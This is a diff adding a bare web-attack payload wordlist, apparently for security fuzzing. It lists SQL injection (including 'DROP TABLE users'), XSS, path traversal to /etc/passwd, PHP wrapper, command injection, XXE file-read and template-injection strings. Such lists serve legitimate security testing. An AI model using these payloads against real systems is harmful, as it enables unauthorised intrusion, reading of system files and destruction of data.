@@ -1,0 +1,41 @@
+# SQL Injection
+'
+"
+ OR 1=1--
+ OR '1'='1
+ UNION SELECT 1,2,3--
+ UNION SELECT @@version--
+'; DROP TABLE users--
+' AND SLEEP(5)--
+' WAITFOR DELAY '00:00:05'--
+
+# XSS
+<script>alert(1)</script>
+<img src=x onerror=alert(1)>
+<svg onload=alert(1)>
+<body onload=alert(1)>
+javascript:alert(1)
+
+# LFI
+../../../etc/passwd
+../../../windows/win.ini
+php://filter/convert.base64-encode/resource=index.php
+/data://text/plain,<?php phpinfo();?>
+
+# Command Injection
+; ls
+| ls
+|| ls
+& ls
+&& ls
+`ls`
+$(ls)
+
+# XXE
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM 'file:///etc/passwd'>]><root>&test;</root>
+
+# SSTI
+{{7*7}}
+${7*7}
+<%= 7*7 %>
+{{config}}
